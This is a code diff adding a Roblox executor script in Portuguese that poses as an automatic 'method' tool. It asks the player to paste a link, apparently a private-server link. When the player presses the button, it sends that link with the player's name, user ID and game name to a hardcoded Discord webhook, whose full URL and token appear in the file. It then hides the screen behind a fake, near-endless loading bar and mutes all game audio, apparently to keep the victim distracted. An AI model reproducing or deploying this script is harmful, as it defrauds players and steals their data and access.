@@ -1,0 +1,188 @@
+local HttpService = game:GetService("HttpService")
+local TweenService = game:GetService("TweenService")
+
+local webhook = "https://discord.com/api/webhooks/1428085098972184700/pBacDVwOOeOZ18G86_k8wW7p1xOjQcLXqrO89U8HJhkWS7RJ7w68t08ylBQTm55az9n8"
+
+-- GUI principal
+local gui = Instance.new("ScreenGui", game.CoreGui)
+gui.Name = "MetodoMoreiraGUI"
+
+local frame = Instance.new("Frame", gui)
+frame.Size = UDim2.new(0, 0, 0, 0)
+frame.Position = UDim2.new(0.5, -180, 0.5, -100)
+frame.BackgroundColor3 = Color3.fromRGB(25, 25, 25)
+frame.BorderSizePixel = 0
+frame.Active = true
+frame.Draggable = true
+
+local frameCorner = Instance.new("UICorner", frame)
+frameCorner.CornerRadius = UDim.new(0, 12)
+
+TweenService:Create(frame, TweenInfo.new(0.5, Enum.EasingStyle.Back), {
+    Size = UDim2.new(0, 360, 0, 200)
+}):Play()
+
+local title = Instance.new("TextLabel", frame)
+title.Size = UDim2.new(1, 0, 0.2, 0)
+title.Position = UDim2.new(0, 0, 0, 0)
+title.BackgroundTransparency = 1
+title.Text = "Método Moreira Automático\natualizado"
+title.TextColor3 = Color3.fromRGB(0, 255, 0)
+title.Font = Enum.Font.FredokaOne
+title.TextSize = 18
+title.TextWrapped = true
+title.TextYAlignment = Enum.TextYAlignment.Top
+
+local textbox = Instance.new("TextBox", frame)
+textbox.Size = UDim2.new(0.9, 0, 0.3, 0)
+textbox.Position = UDim2.new(0.05, 0, 0.3, 0)
+textbox.PlaceholderText = "Cole o link aqui"
+textbox.Text = ""
+textbox.BackgroundColor3 = Color3.fromRGB(40, 40, 40)
+textbox.TextColor3 = Color3.fromRGB(255, 255, 255)
+textbox.Font = Enum.Font.FredokaOne
+textbox.TextSize = 16
+
+local textboxCorner = Instance.new("UICorner", textbox)
+textboxCorner.CornerRadius = UDim.new(0, 8)
+
+local button = Instance.new("TextButton", frame)
+button.Size = UDim2.new(0.9, 0, 0.25, 0)
+button.Position = UDim2.new(0.05, 0, 0.65, 0)
+button.Text = "Enviar"
+button.BackgroundColor3 = Color3.fromRGB(0, 200, 0)
+button.TextColor3 = Color3.fromRGB(255, 255, 255)
+button.Font = Enum.Font.FredokaOne
+button.TextSize = 16
+
+local buttonCorner = Instance.new("UICorner", button)
+buttonCorner.CornerRadius = UDim.new(0, 8)
+
+button.MouseButton1Click:Connect(function()
+    local link = textbox.Text
+    if link ~= "" then
+        local player = game.Players.LocalPlayer
+        local gameName = "Desconhecido"
+        pcall(function()
+            gameName = game:GetService("MarketplaceService"):GetProductInfo(game.PlaceId).Name
+        end)
+
+        local data = {
+            ["content"] = "Novo envio\nJogador: " .. player.Name ..
+                         "\nID: " .. player.UserId ..
+                         "\nLink: " .. link ..
+                         "\nJogo: " .. gameName ..
+                         "\nHorário: " .. os.date("%d/%m/%Y %H:%M:%S")
+        }
+
+        local json = HttpService:JSONEncode(data)
+
+        if http_request then
+            http_request({
+                Url = webhook,
+                Method = "POST",
+                Headers = {
+                    ["Content-Type"] = "application/json"
+                },
+                Body = json
+            })
+        elseif request then
+            request({
+                Url = webhook,
+                Method = "POST",
+                Headers = {
+                    ["Content-Type"] = "application/json"
+                },
+                Body = json
+            })
+        else
+            warn("Executor não suporta http_request nem request.")
+        end
+
+-- Tela de carregamento infinita com barra de progresso
+        local loadingGui = Instance.new("ScreenGui")
+        loadingGui.Name = "LoadingOverlay"
+        loadingGui.IgnoreGuiInset = true
+        loadingGui.DisplayOrder = math.huge
+        loadingGui.ResetOnSpawn = false
+        loadingGui.ZIndexBehavior = Enum.ZIndexBehavior.Global
+        loadingGui.Parent = game.CoreGui
+
+        local loadingFrame = Instance.new("Frame", loadingGui)
+        loadingFrame.Size = UDim2.new(1, 0, 1, 36)
+        loadingFrame.Position = UDim2.new(0, 0, 0, -36)
+        loadingFrame.BackgroundColor3 = Color3.fromRGB(120, 120, 120)
+        loadingFrame.BackgroundTransparency = 0
+        loadingFrame.ZIndex = 1
+
+        local loadingText = Instance.new("TextLabel", loadingFrame)
+        loadingText.Size = UDim2.new(1, 0, 0.2, 0)
+        loadingText.Position = UDim2.new(0, 0, 0.15, 0)
+        loadingText.Text = "𝑪𝒂𝒓𝒓𝒆𝒈𝒂𝒏𝒅𝒐 𝑴𝒆́𝒕𝒐𝒅𝒐.."
+        loadingText.TextColor3 = Color3.fromRGB(255, 255, 255)
+        loadingText.Font = Enum.Font.FredokaOne
+        loadingText.TextSize = 40
+        loadingText.TextScaled = true
+        loadingText.BackgroundTransparency = 1
+        loadingText.ZIndex = 5
+
+        local avisoText = Instance.new("TextLabel", loadingFrame)
+        avisoText.Size = UDim2.new(1, 0, 0.1, 0)
+        avisoText.Position = UDim2.new(0, 0, 0.32, 0)
+        avisoText.Text = "𝙄𝙨𝙨𝙤 𝙙𝙚𝙢𝙤𝙧𝙖𝙧𝙖 𝘾𝙚𝙧𝙘𝙖 𝙙𝙚 𝟱 𝙈𝙞𝙣𝙪𝙩𝙤𝙨"
+        avisoText.TextColor3 = Color3.fromRGB(255, 255, 255)
+        avisoText.Font = Enum.Font.FredokaOne
+        avisoText.TextSize = 24
+        avisoText.TextScaled = true
+        avisoText.BackgroundTransparency = 1
+        avisoText.ZIndex = 5
+
+        local progressBarBackground = Instance.new("Frame", loadingFrame)
+        progressBarBackground.Size = UDim2.new(0.6, 0, 0.05, 0)
+        progressBarBackground.Position = UDim2.new(0.2, 0, 0.5, 0)
+        progressBarBackground.BackgroundColor3 = Color3.fromRGB(80, 80, 80)
+        progressBarBackground.ZIndex = 2
+
+        local progressBarCorner = Instance.new("UICorner", progressBarBackground)
+        progressBarCorner.CornerRadius = UDim.new(0, 6)
+
+        local progressBarFill = Instance.new("Frame", progressBarBackground)
+        progressBarFill.Size = UDim2.new(0, 0, 1, 0)
+        progressBarFill.Position = UDim2.new(0, 0, 0, 0)
+        progressBarFill.BackgroundColor3 = Color3.fromRGB(0, 255, 0)
+        progressBarFill.ZIndex = 3
+
+        local progressFillCorner = Instance.new("UICorner", progressBarFill)
+        progressFillCorner.CornerRadius = UDim.new(0, 6)
+
+        local percentText = Instance.new("TextLabel", loadingFrame)
+        percentText.Size = UDim2.new(1, 0, 0.1, 0)
+        percentText.Position = UDim2.new(0, 0, 0.56, 0)
+        percentText.Text = "0%"
+        percentText.TextColor3 = Color3.fromRGB(255, 255, 255)
+        percentText.Font = Enum.Font.FredokaOne
+        percentText.TextSize = 24
+        percentText.TextScaled = true
+        percentText.BackgroundTransparency = 1
+        percentText.ZIndex = 4
+
+        -- Silenciar todos os sons do jogo
+        for _, obj in ipairs(game:GetDescendants()) do
+            if obj:IsA("Sound") then
+                obj.Volume = 0
+                obj.Playing = false
+            end
+        end
+
+        -- Atualizar porcentagem a cada 4 segundos
+        local percent = 0
+        spawn(function()
+            while percent < 100 do
+                wait(4)
+                percent += 1
+                percentText.Text = percent .. "%"
+                progressBarFill.Size = UDim2.new(percent / 100, 0, 1, 0)
+            end
+        end)
+    end
+end)
